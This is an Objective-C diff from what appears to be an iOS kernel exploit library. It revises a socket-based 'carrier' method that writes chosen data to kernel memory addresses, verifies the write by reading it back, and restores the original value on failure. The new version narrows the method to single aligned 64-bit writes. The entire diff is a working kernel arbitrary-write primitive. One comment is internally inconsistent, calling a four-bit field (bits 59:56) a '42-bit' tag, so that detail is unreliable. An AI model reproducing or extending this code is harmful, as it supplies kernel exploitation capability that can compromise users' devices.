@@ -7,9 +7,7 @@
 #import <sys/socket.h>
 #import <unistd.h>
 
-static NSString* const KRWSocketErrorDomain = @"com.0xjohnny.krw";
 static const uint64_t kSocketPageSize = 0x4000ULL;
-static const size_t kSocketWriteBufferLimit = 1U << 20;
 
 // Rebuild a canonical pointer while preserving the 42-bit allocation tag in
 // bits 59:56. The CPU checks that tag on kernel heap access.
@@ -611,50 +609,19 @@ typedef struct {
 }
 
 - (BOOL)socketCarrierWriteAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size error:(NSError**)error {
-    if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !input || size == 0 || size > kSocketWriteBufferLimit) {
-        return [self fail:@"stable socket write has no ready carrier or exceeds 1 MiB" code:92 error:error];
+    if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !input || size != sizeof(uint64_t) || (address & 7)) {
+        return [self fail:@"stable socket write requires one aligned 64-bit word" code:92 error:error];
     }
-    uint64_t end = 0;
-    if (!KRWIsCanonicalKernelAddress(address) || __builtin_add_overflow(address, (uint64_t)size - 1, &end) || !KRWIsCanonicalKernelAddress(end)) {
-        return [self fail:@"stable socket write range is invalid" code:92 error:error];
-    }
-    NSMutableData* baseline = [NSMutableData dataWithLength:size];
-    if (!baseline || ![self socketCarrierReadAtAddress:address output:baseline.mutableBytes size:size error:error]) return NO;
-    const uint8_t* source = input;
-    size_t attempted = 0;
+    uint64_t baseline = 0;
+    if (![self socketCarrierReadAtAddress:address output:&baseline size:sizeof(baseline) error:error]) return NO;
     NSError* operationError = nil;
-    while (attempted < size) {
-        uint64_t cursor = address + attempted;
-        size_t pageLeft = kSocketPageSize - (cursor & (kSocketPageSize - 1));
-        size_t amount = MIN(size - attempted, MIN((size_t)8, pageLeft));
-        size_t offset = attempted;
-        attempted += amount;
-        if (![self socketCarrierStoreChunkAtAddress:cursor input:source + offset size:amount error:&operationError]) break;
-        uint8_t observed[8] = {0};
-        if (![self socketCarrierReadAtAddress:cursor output:observed size:amount error:&operationError] || memcmp(observed, source + offset, amount) != 0) {
-            if (!operationError) {
-                operationError = [NSError errorWithDomain:KRWSocketErrorDomain code:92 userInfo:@{NSLocalizedDescriptionKey : @"stable socket write readback differed"}];
-            }
-            break;
-        }
-    }
-    if (attempted == size && !operationError) return YES;
-
-    BOOL restored = YES;
-    while (attempted) {
-        uint64_t last = address + attempted - 1;
-        size_t pageUsed = (last & (kSocketPageSize - 1)) + 1;
-        size_t amount = MIN(attempted, MIN((size_t)8, pageUsed));
-        size_t offset = attempted - amount;
-        NSError* restoreError = nil;
-        if (![self socketCarrierStoreChunkAtAddress:address + offset input:(uint8_t*)baseline.bytes + offset size:amount error:&restoreError]) {
-            restored = NO;
-        } else {
-            uint8_t observed[8] = {0};
-            if (![self socketCarrierReadAtAddress:address + offset output:observed size:amount error:&restoreError] || memcmp(observed, (uint8_t*)baseline.bytes + offset, amount) != 0) restored = NO;
-        }
-        attempted = offset;
-    }
+    uint64_t observed = 0, requested = 0;
+    memcpy(&requested, input, sizeof(requested));
+    BOOL stored = [self socketCarrierStoreChunkAtAddress:address input:input size:size error:&operationError] &&
+                  [self socketCarrierReadAtAddress:address output:&observed size:size error:&operationError] && observed == requested;
+    if (stored) return YES;
+    BOOL restored = [self socketCarrierStoreChunkAtAddress:address input:&baseline size:size error:nil] &&
+                    [self socketCarrierReadAtAddress:address output:&observed size:size error:nil] && observed == baseline;
     if (!restored) _socket.faulted = YES;
     return [self fail:[NSString stringWithFormat:@"stable socket write failed (%@); rollback=%@", operationError.localizedDescription ?: @"unknown", restored ? @"succeeded" : @"failed"]
                  code:92
